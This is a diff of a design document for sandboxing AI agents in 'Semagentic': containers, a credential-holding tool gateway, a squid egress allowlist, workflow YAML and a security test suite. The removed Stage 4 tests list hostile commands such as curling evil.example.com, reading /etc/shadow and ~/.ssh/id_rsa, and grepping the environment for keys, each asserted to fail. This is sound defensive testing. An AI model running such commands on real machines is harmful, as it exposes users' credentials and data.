+  destroy work nobody asked to lose.
+- **Ending is asked for.** A browser conversation ends when the user presses *End this
+  chat*. A channel conversation has no button, so it ends after the workflow's idle
+  timeout. Neither ends because a connection did.
+- **An approval with nobody attached is refused.** A mutation gated on a person is not
+  assumed when there is no person. The turn carries on with the call denied, exactly as if
+  the user had said no. Failing closed is the safe default. Queueing the request until
+  someone attaches, or delivering it into the chat, is the better product. Neither is
+  built.
 
 ### 5.3 Deployment requirements
 
 **Local**
 
-- Docker or Podman — Docker Desktop **not** required (§6)
-- Windows: WSL2 enabled; macOS: nothing extra; Linux: nothing extra
-- ~8 GB RAM; no inbound ports; no TLS; no accounts
+- Python 3.10+ and a Docker-compatible CLI
+- Windows: a WSL2 distribution. macOS and Linux: nothing extra
+- no inbound ports, no TLS, no accounts — a chat channel needs no inbound port either
+  (§1.7)
 
 **Remote (the user's own host)**
 
-- The same container runtime, plus TLS between client and host
+- the same, plus SSH access from the laptop
 - **A headless secret store.** There is no login keychain on a server, and this catches
-  people out. The options are the host's own store (systemd credentials, a cloud KMS the
-  user owns), or an operator-supplied passphrase entered once at service start and held
-  in memory. Whichever you pick, the gateway and proxy must fail to start rather than
-  run without secrets — a proxy with no LLM key silently breaks every agent.
+  people out. The encrypted file works headless: the passphrase is typed in the browser
+  and held only in the gateway's and relay's memory. Starting a workflow is refused while
+  either store is locked. Running without secrets would be worse, because a gateway with
+  no LLM key silently breaks every agent.
 - **No nested virtualization requirement.** This is the payoff of dropping
-  multi-tenancy: `runc` on an ordinary VM is sufficient, so any $5 cloud box or home
-  server works. Firecracker/Kata would demand bare-metal instances; keep that as an
-  opt-in for customers who ask, not a baseline.
-- A registry the user can pull from — or ship images as files for air-gapped installs
+  multi-tenancy: `runc` on an ordinary VM is sufficient, so any small cloud box or home
+  server works. Firecracker and Kata would demand bare-metal instances. Keep them as an
+  opt-in for users who ask, not a baseline.
+- a registry the user can pull from, or images shipped as files for air-gapped installs
 
 ---
 
 ## 6. Packaging and distribution
 
-Because every user runs their own instance, **installation is your product surface**,
-not an implementation detail. This section is as important as the security ones.
+Because every user runs their own instance, **installation is the product surface**, not
+an implementation detail. This section is as important as the security ones. Most of it
+is *not built*: the images exist, and the installers do not.
 
-### 6.1 One image, three delivery forms
+### 6.1 Two images, one per contained process
 
-Build a single multi-arch Linux OCI image and deliver it three ways:
+The runtime and the egress proxy are the two processes that run in containers, and each
+has its own image.
+
+- **The runtime image** is a Python base plus the runtime's source files. The runtime
+  imports nothing outside the standard library, so there is no `pip install` step. The
+  image is built from a list of files rather than the whole package, which is what keeps
+  `secrets.py` and the gateway out of it (§1.2).
+- **The proxy image** is squid plus the two helper scripts that answer its questions, and
+  the host matcher they share with the rest of the system (§7.6).
+
+Both should be built multi-arch from day one. Retrofitting multi-arch after a compiled
+dependency has landed in a base image is a bad week.
 
 ```bash
-docker buildx build --platform linux/amd64,linux/arm64 -t semagentic/runtime:1.4 --push .
+docker buildx build --platform linux/amd64,linux/arm64 -t semagentic/runtime:<version> --push .
 ```
 
 | Host | Delivery | VM layer |
 |---|---|---|
-| **Linux** | pull the image, run under Docker/Podman | none needed |
-| **Windows** | `docker export` → `wsl --import` as a private distro | WSL2, built into Windows |
-| **macOS 26 + Apple Silicon** | Apple's `container` — a lightweight VM per container | Virtualization.framework |
-| **macOS, older/Intel** | Colima or Podman Desktop | Virtualization.framework |
+| **Linux** | pull the images, run under Docker or Podman | none needed |
+| **Windows** | `docker export` → `wsl --import` as a private distribution | WSL2, built into Windows |
+| **macOS 26 + Apple Silicon** | Apple's `container`: a lightweight VM per container | Virtualization.framework |
+| **macOS, older or Intel** | Colima or Podman Desktop | Virtualization.framework |
 
-Multi-arch from day one is nearly free; retrofitting it after a compiled dependency has
-landed in your base image is a bad week.
+The relay is a host process today. It becomes a container if channel plugins ever become
+installable by anyone but Semagentic. At that point the container stops being an
+increment and becomes the boundary that makes third-party plugins safe to run at all
+([relay.md](relay.md)).
 
 ### 6.2 Do not require Docker Desktop
 
-It is a licensed product for larger companies, so "install Docker Desktop first" turns
-onboarding into a procurement ticket — the most common reason an on-prem rollout stalls.
-You do not need it: WSL2 and Virtualization.framework ship with the OS, and
-`wsl --import` takes the rootfs straight out of your OCI image. Your installer should
-set this up, not a README.
+Docker Desktop is a licensed product for larger companies. "Install Docker Desktop
+first" turns onboarding into a procurement ticket, which is the most common reason an
+on-prem rollout stalls. It is not needed: WSL2 and Virtualization.framework ship with the
+OS, and `wsl --import` takes a root filesystem straight out of an OCI image. The
+installer should set this up, not a README. Docker Desktop is the tested path today
+because no installer exists yet.
 
 ### 6.3 Isolation quality varies by host
 
-| Host | Boundary between agent and the rest of the machine |
+| Host | Boundary between an agent and the rest of the machine |
 |---|---|
 | Linux, Docker | namespaces + cgroups; one shared kernel |
 | Windows, WSL2 | one shared WSL2 kernel for everything, itself inside a Hyper-V VM |
 | macOS 26, `container` | a separate lightweight VM per container — the strongest of the three |
 
-Design assuming the weakest, and state the difference in your docs. A user running on
-Windows should not be told they have VM-grade isolation between two agents.
+Design assuming the weakest, and state the difference in the user guide. A user running
+on Windows should not be told they have VM-grade isolation between two agents.
 
 ### 6.4 Versioning
 
 The processes need an explicit wire contract:
 
-- Version the wire protocol between client, gateway and runtime explicitly; refuse to
-  start on a mismatch with a clear message rather than failing subtly
-- Pin the runtime image tag to the app version — never `:latest`
-- Treat the agent-spec schema as public API; additive changes only
+- version the wire protocol between client, root, supervisor, gateway, relay and runtime;
+  refuse to start on a mismatch with a clear message rather than failing subtly
+- pin each image tag to the app version — never `:latest`
+- treat the workflow format as public API: additive changes only, under its `version`
+  field
 
 ### 6.5 Support without observability
 
-You cannot read a user's logs. Ship a `semagentic diagnose` command that writes one
-redacted file: versions of every process, backend and runtime in use, container
-inspect output, proxy allowlist, last N tool calls with arguments elided, and the
-result of a self-test that starts a sandbox and runs one tool. Redaction must be
-verified by a test — a diagnostics bundle that leaks a key is worse than no bundle.
+Nobody but the user can read the user's logs. Two things make support possible anyway.
+
+The first is built. With `audit_mode: true`, root writes one JSONL audit log per
+conversation, with every hop of every pass. Every entry is redacted where it is produced:
+any field whose key names a credential is masked before it is written. Redaction matches
+on the key rather than the shape of the value, because a secret is identified by what it
+is for.
+
+The second is not built: a `semagentic diagnose` command that writes one redacted file.
+It would hold the version of every process, the backend and isolation runtime in use, the
+container inspect output, the proxy allowlist, the last *N* tool calls with arguments
+elided, and the result of a self-test that starts a sandbox and runs one tool. Its
+redaction must be verified by a test. A diagnostics bundle that leaks a key is worse than
+no bundle at all.
 
 ---
 
-## 7. Pseudo-code
+## 7. Mechanisms in outline
 
-### 7.1 Agent spec — authored by users
+### 7.1 The workflow document — authored by users
 
-One file per agent. The user has several; this is the bookkeeper's neighbour.
+One file per workflow, `workflow.yaml`. This is the `gameday` workflow from §1.5,
+shortened:
 
 ```yaml
-id: priya                       # stable — audit trail and credential grants key on this
-name: "Priya, research analyst"
-persona: |
-  You are meticulous. You always cite sources.
-base: research-v3               # from YOUR catalog — users don't write Dockerfiles
-
-tools: [Read, Grep, WebSearch, WebFetch]
-
-workspace:                      # the ONLY folders mounted, with per-path mode
-  - { path: ~/projects/q3,  mode: rw }
-  - { path: ~/reference,    mode: ro }
-
-credentials: [drive:readonly]   # the gateway will mint nothing else for this agent
-limits: { memory: 2g, timeout: 30m }
+format: semagentic.workflow
+version: 0.1
+settings:
+  name: NFL GameDay Telegram Bot
+  input: telegram                 # the channel this workflow receives from, or "Prompt"
+  idle_timeout_minutes: 5         # a channel conversation's end
+  egress_allowlist: [nfl.com, espn.com, cbssports.com]   # where its tools may fetch from
+nodes:
+  - name: operator                # the node's identity: its folder, its edges, its session
+    kind: agent
+    can_interact: true            # owns the workflow's input and output ports
+    config:
+      model: vllm/unsloth/Qwen3.8-27B-NVFP4
+      allowed_tools: [Emit]       # faces strangers, so it can do nothing else
+    prompt: You are the operator of the "NFL GameDay Bot" …
+  - name: expert
+    kind: agent
+    can_interact: false           # no port onto the outside at all
+    config:
+      model: gpt-5.6-sol
+      allowed_tools: [Emit, WebSearch, WebFetch]
+    prompt: You find facts and answers for the operator …
+edges:                            # the only paths between nodes (§1.6)
+  - { name: ask,     from: operator, to: expert }
+  - { name: explain, from: expert,   to: operator }
 ```
 
-Contrast the bookkeeper: `workspace: [~/finance]`, `credentials: [quickbooks:rw]`,
-and no `WebFetch` at all. Neither agent can see the other's folders or spend the
-other's credentials, and neither grant is a superset of the other.
+Users author nodes, prompts, tool grants, edges and workflow settings. They do not write
+Dockerfiles. A node that needs its own code or data gets it from its sources folder,
+mounted read-only at `/src`, and runs it on the one curated runtime image. Arbitrary user
+Dockerfiles would mean running a build farm and auditing supply chains.
 
-Users author id, persona, tool grants, workspace paths and modes, credential grants,
-and a base image **name**. You author and maintain the images; arbitrary user
-Dockerfiles means running a build farm and auditing supply chains.
-
-### 7.2 Supervisor — starting a session
+### 7.2 Supervisor — starting a node run
 
 ```python
-def start_session(spec: AgentSpec) -> Session:
-    validate(spec)                                    # schema + every path exists
-    warn_on_overlap(spec, running_agents())           # §1.5 — silent scope leak
+def start_node(spec: NodeSpec, settings: WorkflowSettings) -> NodeRuntime:
+    cfg.working_dir = prepare_node_workspace(spec, settings)   # fresh spec copy, empty mailboxes
+    session_id  = mint_session_id()
+    token       = mint_session_token()      # for the gateway
+    proxy_token = mint_session_token()      # for the proxy — one credential per boundary
 
-    session = Session(id=uuid4(), agent_id=spec.id, spec=spec,
-                      token=mint_session_token(spec.id))   # token carries agent identity
-    policy.write(session.id, compile_policy(spec))    # local file, not a service
-    handle = backend.start(session)
-    return session.with_handle(handle)
+    gateway.register_session(session_id, token, proxy=gateway_proxy_url(session_id, proxy_token))
+    proxy.register_session(session_id, proxy_token, node=spec.name)
+    network = proxy.network_for(session_id)          # --internal; the proxy is the only peer
+
+    endpoint = GatewayEndpoint(host, port, session_id, token,
+                               proxy=proxy_url(session_id, proxy_token))
+    backend.start_session(cfg, approver, endpoint, rid, network)   # §3.5: registration first
+    return NodeRuntime(backend, session_id, proxy_token, network)
 ```
 
-### 7.3 Backend — the local implementation
+In a supervisor, `gateway` and `proxy` are thin handles that ask root over the
+supervisor's pipe. Root holds the real ones (§3.1). Any failure after the first
+registration revokes everything granted so far before it is reported.
+
+### 7.3 Backend — the container launch
 
 ```python
-class DockerBackend(Backend):
-    def start(self, session) -> SandboxHandle:
-        c = docker.from_env().containers.run(
-            image        = image_for(session.spec.base),
-            detach       = True,
-            network      = net_for(session.agent_id),   # per-agent, --internal
-            mem_limit    = session.spec.limits.memory,
-            nano_cpus    = 2_000_000_000,
-            read_only    = True,                # root fs read-only …
-            volumes      = {                    # … except this agent's own folders
-                m.path: {"bind": f"/workspace/{m.name}", "mode": m.mode}
-                for m in session.spec.workspace          # rw or ro, per path
-            },
-            cap_drop     = ["ALL"],
-            security_opt = ["no-new-privileges"],
-            user         = "10001:10001",
-            runtime      = self.runtime,        # "runc" by default
-            environment  = {                    # ← the complete list from §4.3
-                "SESSION_ID":    session.id,
-                "SESSION_TOKEN": session.token,
-                "GATEWAY_URL":   GATEWAY_URL,
-                "HTTPS_PROXY":   PROXY_URL,
-            },
-        )
-        return SandboxHandle(id=c.id, addr=f"ws://localhost/attach/{c.id}")
+argv = [
+    "docker", "run", "-i",                      # never -t: a TTY corrupts JSON-lines framing
+    "--rm", "--name", container_name(session_id),
+    "--label", f"semagentic.session={session_id}",   # found again after a crash (§3.6)
+    "--read-only", "--tmpfs", "/tmp",           # root filesystem read-only …
+    "--cap-drop", "ALL",
+    "--security-opt", "no-new-privileges",
+    "--user", f"{uid}:{gid}",                   # the invoking user: not root
+    "-v", f"{workspace}:/workspace",            # … except this node's own folder
+    "-v", f"{sources}:/src:ro",                 # only when it has something in it
+    "--network", network,                       # this node's own, --internal
+    "-e", "HTTPS_PROXY", "-e", "HTTP_PROXY",    # by name: values never on a command line
+    image, "python", "-m", "semagentic.runtime", "--stdio",
+]
 ```
 
 ```bash
-# one network per agent: --internal blocks the outside, and separate networks
-# (or disabled ICC) block sandbox-to-sandbox reachability — see §1.5
-docker network create --internal \
-  --opt com.docker.network.bridge.enable_icc=false \
-  sandbox-net-priya
+# one network per node run: --internal blocks the outside, and a network of its
+# own blocks sandbox-to-sandbox reachability (§1.5)
+docker network create --internal --label semagentic.session=<id> <network>
+docker network connect --alias semagentic-proxy <network> <proxy container>
 ```
 
-The `volumes` comprehension is where §1.1's scope-creep control actually lives, and
-`net_for(agent_id)` is where lateral reach is stopped. Everything an agent can see, it
-can see because one of those two lines put it there — which also makes them the first
-place to look when it sees something it shouldn't.
+The two `-v` lines are where §1.1's scope-creep control actually lives, and `--network`
+is where lateral reach is stopped. Everything a node can see, it can see because one of
+those lines put it there. That also makes them the first place to look when it sees
+something it shouldn't.
 
-### 7.4 Agent runtime — the change to `agent.py`
+The container runs as the invoking user rather than a fixed uid. A fixed uid can read a
+bind-mounted workspace but not write it, since the folder belongs to the user. With one
+tenant mounting their own folders, "not root" is the property that matters.
 
-Currently `Agent._dispatch` calls `tool.call_multimodal(input)` in-process for every
-tool. It becomes a two-way switch on the tool class from §1.2:
+### 7.4 Agent runtime — dispatching a tool call
+
+The agent loop resolves every tool call in one place. It is a two-way switch on the tool
+class from §1.2:
 
 ```python
 def _dispatch(self, tu: ToolUse):
-    tool = self.registry.get(tu.name)          # workspace tools only, in-sandbox
+    if tu.name not in self.granted:              # this node's allowed_tools
+        return error(f"'{tu.name}' is not one of this node's tools: {self.granted}")
 
-    if tool is not None:                       # Read/Write/Edit/Ls/Glob/Grep/Bash
-        return tool.call_multimodal(tu.input), False   # unchanged from today
+    tool = self.registry.get(tu.name)            # workspace tools, in the sandbox
+    if tool is not None:
+        return tool.call(tu.input)
 
-    return self._remote_invoke(tu)             # credentialed tools → gateway
-
-def _remote_invoke(self, tu: ToolUse):
-    r = http.post(f"{GATEWAY_URL}/invoke",
-                  headers={"Authorization": f"Bearer {SESSION_TOKEN}"},
-                  json={"session": SESSION_ID, "tool": tu.name, "args": tu.input},
-                  timeout=TOOL_TIMEOUT)
-    if r.status_code == 403:
-        return ToolResultContent.text(f"'{tu.name}' not permitted"), True
-    if r.status_code == 408:
-        return ToolResultContent.text("tool timed out"), True
-    return ToolResultContent.from_json(r.json()), r.json().get("is_error", False)
+    return self.gateway.invoke(tu.name, tu.input)   # credentialed tools → gateway
 ```
 
 Two consequences worth being explicit about:
 
-- **Workspace tools are not authorized by the gateway.** Their containment is the
-  sandbox: `read_only` root, one bind-mounted folder, `cap_drop ALL`, and the
-  `--internal` network. If `Bash` reaches something it shouldn't, that is a sandbox
-  configuration bug, not a policy bug.
-- **The tool *list* is still policy.** The in-sandbox registry is built from
-  `spec.tools`, so an agent not granted `Bash` never has it registered. The gateway
-  independently enforces its own list — the sandbox-side list is advisory, since the
-  model shares a process with it.
+- **Workspace tools are not authorized by the gateway.** Their containment is the sandbox:
+  a read-only root, the node's own mounts, no capabilities, and an internal network. If
+  `Bash` reaches something it shouldn't, that is a sandbox configuration bug, not a
+  policy bug.
+- **The tool list is policy, and a list kept inside the sandbox is advisory.** The runtime
+  refuses a tool the node was not granted, and offers the model only the tools it may
+  call. But the runtime shares its sandbox with whatever the model makes `Bash` do. The
+  gateway must therefore enforce each node's list independently. It does not yet: today a
+  registered session may call every gateway tool (§9.1).
 
 ### 7.5 Tool gateway
 
-Serves **credentialed tools only** — its registry is a strict subset of `tools/`.
+The gateway serves two callers over two routes, and the route says who is calling:
 
 ```python
-@app.post("/invoke")
-def invoke(req, session = Depends(session_auth)):    # token → session AND agent_id
-    policy = policy_store.get(req.session)
+# The control pipe: the gateway's stdin and stdout, which only root holds.
+CONTROL = {"register_session", "end_session", "endpoint", "unlock", "needs_unlock",
+           "secrets_status", "get_secrets", "set_secrets", "shutdown", "ping", …}
+# The tool socket: everything a sandbox can send.
+TOOLS = {"describe", "invoke", "proxy_http", "proxy_http_stream"}
 
-    if req.tool not in policy.allowed_tools:          # this agent's grants, not the user's
-        audit(session.agent_id, req, "DENIED"); raise Forbidden()
-
-    if registry.get(req.tool).requires_approval(req.args):
-        if not await ask_user(session, req):          # round-trip to the client
-            audit(session.agent_id, req, "REJECTED"); raise Forbidden()
-
-    creds  = broker.mint(session.agent_id, req.tool, ttl=300)   # §4.5
-    result = registry.call_multimodal(req.tool, req.args, creds)
-    audit(session.agent_id, req, "OK", bytes=len(result))
-    return result
+def serve_tool_frame(frame):
+    if frame.method not in TOOLS:
+        raise Forbidden(frame.method)
+    session = sessions.check(frame.session_id, frame.token)    # hmac.compare_digest
+    with egress_as(session.proxy):                             # leaves as the calling node
+        return handle(frame, session)
 ```
 
-`requires_approval` and the registry are code you already have — moved, not rewritten.
+A sandbox has no frame it could send that would register a session for itself. No frame
+carries a sender name that could be forged, because the route a frame arrived on already
+answers that.
+
+Each session has its own entry, so nodes running at once never displace each other's
+grants, and a node that finishes ends only its own. A tool that raises fails that frame,
+not the gateway: part of what reaches a tool is what a model chose to send, so a
+malformed argument must not be able to end a conversation.
+
+**Approval belongs here too.** A credentialed tool that needs the user's approval should be
+gated at the gateway, which can ask the user through root, rather than in the runtime,
+which a subverted sandbox can skip. Today the runtime asks, under `ask` permissions,
+through its supervisor. Gateway-side approval is *not built*.
 
 ### 7.6 Egress proxy — configuration only
 
 ```squid
-acl allowed dstdomain api.anthropic.com .wikipedia.org
-http_access allow allowed
+auth_param basic program … session_auth.py sessions.json         # who is this? a live session, on its own token
+external_acl_type session_egress … session_acl.py sessions.json  # may this session reach that host?
+http_access deny !authenticated
+http_access allow CONNECT gateway_host gateway_port    # the tool channel: always open to a live session
+http_access deny CONNECT !SSL_ports
+http_access allow allowed_by_session
 http_access deny all
-access_log /var/log/squid/access.log      # the user's exfiltration audit trail
+access_log stdio:/var/log/squid/access.log             # the user's exfiltration audit trail
 ```
+
+Squid enforces and the helpers decide. Both helpers answer from one session file that the
+supervisor writes, and they re-read it when it changes. Granting or revoking a node costs
+a file write and no squid restart. The file's directory is mounted into the container,
+never the file itself. The supervisor replaces the file atomically, which swaps its inode,
+and a single-file bind mount keeps following the old inode. Squid would go on reading the
+copy that existed when it started, and revocation would silently not happen.
+
+The proxy runs with every Linux capability dropped, and it never terminates TLS (§4.4).
+
+**The allowlist.** The managed policy starts from a curated baseline of hosted model
+providers and built-in search backends. A workflow's `egress_allowlist` extends that
+baseline. An entry is a glob on the host name, and a plain domain also covers its `www.`
+host. One proxy serves the whole install, so the policy is install-wide and set by the
+running workflow.
+
+**An empty allowlist allows everything, and that is the default.** Exfiltration control
+is therefore opt-in per workflow today. The access log still records every destination,
+attributed to the node that reached it. Default-deny is the design's intent (§9.1).
+
+**An organisation's proxy replaces this one.** When the install is pointed at a proxy it
+did not start, no Semagentic proxy runs and no Semagentic allowlist applies. The
+organisation's policy decides what is reachable, and the user guide says so rather than
+implying a boundary Semagentic does not control.
 
 ---
 
-## 8. Development stages
+## 8. Testing the boundaries
 
-Each stage is independently shippable and leaves the system working. **Do not start the
-next stage until the previous stage's tests are green and in CI.**
-
-### Stage 0 — Truth in naming (½ day)
-
-- Rename `sandbox.py` → `workspace_paths.py`; `Sandbox` → `WorkspacePaths`
-- README: state plainly that `Bash` is unconfined and runs with the user's privileges
-
-**Tests:** existing suite passes after rename. Add `test_bash_escapes_workspace` that
-*asserts the current, insecure behaviour* — a failing-by-design marker that flips to the
-correct assertion in Stage 4.
-
-### Stage 1 — Split the tool gateway out of the process (1 week) ← highest leverage
-
-- Split `tools/` by class (§1.2): workspace tools stay registered in the runtime;
-  `search.py` and `web.py` move to a new `gateway/` process
-- `Agent._dispatch` → two-way switch (§7.4)
-- Move `TAVILY_API_KEY`, `BRAVE_SEARCH_API_KEY`, `SERPAPI_API_KEY` reads out of
-  `tools/search.py` and into the gateway
-- Gateway runs as a **different uid**
-
-**Tests:**
-
-- `test_agent_loop.py` passes unchanged against an in-process fake gateway
-- New: agent process started with a scrubbed environment still completes a full
-  Write→Read→answer cycle
-- New: `assert "ANTHROPIC_API_KEY" not in agent_process_env`
-- New: gateway returns 403 for a tool not in `allowed_tools`; the model receives it as a
-  recoverable `is_error` result
-
-**Done when:** the agent process holds no secrets and the loop still works.
-
-### Stage 2 — The client seam (3–4 days)
-
-- `cli.py` splits into `client/` (rendering, approval prompts) and the runtime
-- Define the wire protocol for `AgentEvent` — your dataclasses are already the schema
-- Approval becomes a round-trip: gateway → client → gateway
-
-**Tests:** golden transcript — a scripted provider produces a byte-identical event
-stream in-process and over the socket. Client disconnect mid-turn leaves no orphan.
-
-### Stage 3 — Containerize + the Backend ABC (1 week)
-
-- Dockerfile for the agent runtime; multi-arch build
-- `Backend` ABC + `DockerBackend`; supervisor with `start_session` / `stop_session`
-- One curated base image; per-agent workspace bind-mounts with `ro`/`rw` (§7.3)
-- Agent identity (`spec.id`) carried in the session token
-- Overlap warning when two agents mount intersecting paths
-
-**Tests:** same golden transcript passes with the runtime in a container. Container runs
-as uid 10001, `read_only` root, `cap_drop ALL`. A path outside the mount is unreachable
-even from `Bash`. A path mounted `ro` cannot be written. **Two agents run concurrently
-and neither can read the other's mount.** Resource limits enforced (OOM kill observed
-and reported cleanly).
-
-### Stage 4 — Network lockdown (3–4 days)
-
-- Per-agent `--internal` network with ICC disabled (§1.5)
-- Squid with an install-level allowlist, or an org proxy whose policy is managed outside Semagentic
-- Proxy injects the LLM key (§4.4)
-
-**Tests (the security suite — runs in CI forever after):**
-
-- `Bash: curl http://evil.example.com` → fails
-- `Bash: curl https://api.anthropic.com` → succeeds *without* a key in the sandbox
-- `Bash: cat /etc/shadow` → fails
-- `Bash: cat ~/.ssh/id_rsa` → fails (outside the mount)
-- `Bash: env | grep -i key` → returns nothing sensitive
-- **Agent A cannot reach agent B's sandbox** on any port
-- Stage 0's escape marker now flips to asserting failure
-
-### Stage 5 — Workspace safety and credential storage (1 week)
-
-- Move secrets from `.env` to the OS keychain; `SecretStore` ABC
-- `broker.mint(agent_id, tool)` with TTL and **per-agent** credential grants (§4.5)
-- **Reversible workspace**: snapshot or git-backed overlay so each turn is a reviewable
-  diff with a one-command revert
-
-**Tests:** minted token expires and the next call re-mints. An agent without a grant for
-an account gets 403 rather than a token. Two agents sharing one underlying account
-receive tokens with different scopes. No long-lived credential appears in any log line
-or diagnostics bundle. A destructive agent turn (`rm -rf` inside the workspace) is fully
-recoverable by the revert path.
-
-### Stage 6 — Packaging for distribution (1–2 weeks)
-
-- Installer per platform; WSL2 `--import` path on Windows; `container`/Colima on macOS
-- Version handshake between client, supervisor, gateway and runtime
-- `semagentic diagnose` with verified redaction
-
-**Tests:** clean-machine install succeeds on Windows, macOS and Linux in CI. Version
-mismatch produces a clear refusal, not a subtle failure. Redaction test asserts no
-secret pattern appears in a diagnostics bundle.
-
-### Stage 7 — Remote host as a deployment target (1 week)
-
-- `RemoteDockerBackend`; TLS between client and host; orphan reaping
-
-**Tests:** the **same** golden transcript and the **same** security suite pass against a
-remote backend with only a config change. If any test needs modifying to pass remotely,
-the abstraction leaked — fix the abstraction, not the test.
-
-### Stage 8 — Agent-to-agent delegation (2 weeks, optional)
-
-Only once Stages 3-5 enforce per-agent grants end to end.
-
-- `delegate:<agent-id>` becomes a real capability; the gateway mediates every message
-- Delegate runs in its own sandbox under its own grants; caller inherits nothing
-- Cycle detection and a fan-out budget per originating request
-- The information-flow policy chosen in §1.6, surfaced in the UI
-
-**Tests:** an agent without a `delegate:` grant cannot address another agent. A delegate
-runs with its own mounts, verified by asserting the caller still cannot read them
-directly. `A -> B -> A` terminates. A delegation chain exhausts its budget and fails
-cleanly. The full security suite passes unchanged with delegation enabled.
+Every claim in this document is about processes, so each one is tested against processes
+rather than asserted in prose. [designs.md](designs.md) lists the test files and what each
+holds down.
 
 ### 8.1 Testing strategy
 
 Four layers, each cheap to run:
 
-1. **Unit** — policy evaluation, spec validation, path checks. No I/O.
-2. **Golden transcript** — scripted provider (the pattern already in
-  `test_agent_loop.py`), asserting the full event sequence. This is your regression net
-  across every stage and deployment shape.
-3. **Security suite** — the escape tests from Stage 4. Add one test for every boundary
-   you claim. A boundary without a test is a comment.
-4. **End-to-end** — one real model call per provider, nightly, not per-commit.
+1. **Unit** — policy evaluation, workflow validation, path checks. No I/O.
+2. **Session contract** — a scripted provider driving real processes, asserting the full
+   event sequence. The same contract is driven over every transport, so it is the
+   regression net across every deployment shape.
+3. **Security suite** — the escape tests in §8.2. Add one test for every boundary
+   claimed. A boundary without a test is a comment.
+4. **End-to-end** — one real model call per provider, run occasionally, not per commit.
 
-The invariant worth protecting: **layers 2 and 3 never change as the deployment
-changes.** They are how you prove the seam held.
+The invariant worth protecting: **layers 2 and 3 never change as the deployment changes.**
+They are how the seam is proven to hold. If a test needs modifying to pass in a new
+deployment shape, the abstraction leaked. Fix the abstraction, not the test.
+
+### 8.2 The security suite
+
+| Claim | Test |
+|---|---|
+| a node reaches what the allowlist names, and is refused what it does not | `test_egress_container.py` |
+| a sandbox has no route to the internet, or to the gateway, except through the proxy | `test_egress_container.py` |
+| **one sandbox cannot reach another** | `test_egress_container.py` |
+| the access log names the node that reached out | `test_egress_container.py` |
+| a path outside the mounts is unreachable even from `Bash`; `/src` cannot be written | `test_container_launcher.py` |
+| the container is confined, does not run as root, and gets no credential on its command line | `test_container_launcher.py` |
+| only the gateway and the relay read the secret store, checked statically and in live processes | `test_secret_process_boundary.py` |
+| the runtime imports nothing outside itself, and cannot construct a gateway | `test_process_boundaries.py` |
+| a session is registered before its runtime starts | `test_process_boundaries.py` |
+| no passphrase or session token reaches a log | `test_process_logging.py` |
+| uncontained, `Bash` escapes the path check — the reason §2.2 exists | `test_bash_escapes_workspace.py` |
+
+The container tests skip without a container runtime. That is not the same as passing.
+
+Adding a module to the secret store's allowed readers is a security decision, not a
+refactor. It widens a secret's blast radius by one process.
 
 ---
 
-## 9. Sequencing summary
+## 9. What the design leaves open
 
-| Stage | Buys | Effort |
+### 9.1 Designed, not built
+
+| Piece | Where | Why it matters |
 |---|---|---|
-| 0 Naming | stop believing a false guarantee | ½ day |
-| 1 Gateway split | **the user's keys out of the model's reach** | 1 wk |
-| 2 Client seam | local/remote becomes possible | 3–4 d |
-| 3 Containerize | per-agent workspace scoping actually enforced | 1 wk |
-| 4 Network lockdown | **exfiltration blocked**, agents isolated from each other | 3–4 d |
-| 5 Workspace safety | destructive writes revertible; credentials granted per agent | 1 wk |
-| 6 Packaging | other people can install it | 1–2 wk |
-| 7 Remote | runs on a host they own | 1 wk |
-| 8 Delegation | agents collaborate without sharing trust | 2 wk |
+| Reversible workspace | §1.1 | turns a destructive write into an annoyance |
+| Default-deny egress | §7.6 | today an empty allowlist allows everything, so exfiltration control is opt-in |
+| Per-node tool grants at the gateway | §1.5, §7.4 | the runtime's list is advisory against a subverted sandbox |
+| Approval at the gateway | §7.5 | a subverted runtime can skip asking |
+| Per-node credential grants and minting | §4.2, §4.5 | needed before any SaaS tool |
+| Constrained edges, and approval on first use | §1.6 | narrows the confused-deputy channel |
+| Dynamic delegation | §1.6 | agents choosing collaborators at run time |
+| Container limits | §1.5 | bounds CPU, memory and wall-clock per node |
+| Docker socket proxy | §3.4 | narrows the most privileged access in the design |
+| TLS transport with a configured token | §3.3, §5.1 | remote access without an SSH tunnel |
+| Configurable isolation runtime | §1.4, §5.1 | gVisor for users who want a kernel boundary |
+| Approvals delivered into the chat | §5.2 | a channel-driven workflow can ask its user |
+| Installers and multi-arch images | §6.1, §6.2 | other people can install it without Docker Desktop |
+| Version handshake | §6.4 | a mismatch refuses clearly instead of failing subtly |
+| `semagentic diagnose` | §6.5 | support without access to the user's machine |
 
-Stages 1 and 3–5 carry the security value and map one-to-one onto the four failure modes
-in §1.1: keys out of reach, workspace scoping, egress, revertible writes, and per-agent
-grants. Stage 6 is what turns a tool you use into a product other people use.
-Everything after Stage 3 should be a configuration change if the seam was built
-correctly — and Stage 7 failing to be a config change is the signal that it wasn't.
-
-### 9.1 Deliberately out of scope
+### 9.2 Deliberately out of scope
 
 Multi-customer hosting: tenant identity, per-tenant secret namespacing, quotas, and
-kernel-level isolation between tenants. All of it is additive on top of this design
-rather than a rewrite — the seam from Stage 2 is what keeps that true, and the per-agent
-grant model in §1.5 is the same shape one level down, so a tenant becomes a container of
-agents rather than a new concept.
-
-Agent-to-agent delegation is designed in §1.6 and staged last (Stage 8). Everything
-before it should be built as though delegation is coming, because it is — the reserved
-keyword and the agent-keyed grant model are what keep it from becoming a rewrite.
+kernel-level isolation between tenants. All of it is additive on top of this design rather
+than a rewrite. The client seam is what keeps that true. The per-node grant model in §1.5
+is the same shape one level down, so a tenant becomes a container of workflows rather than
+a new concept.
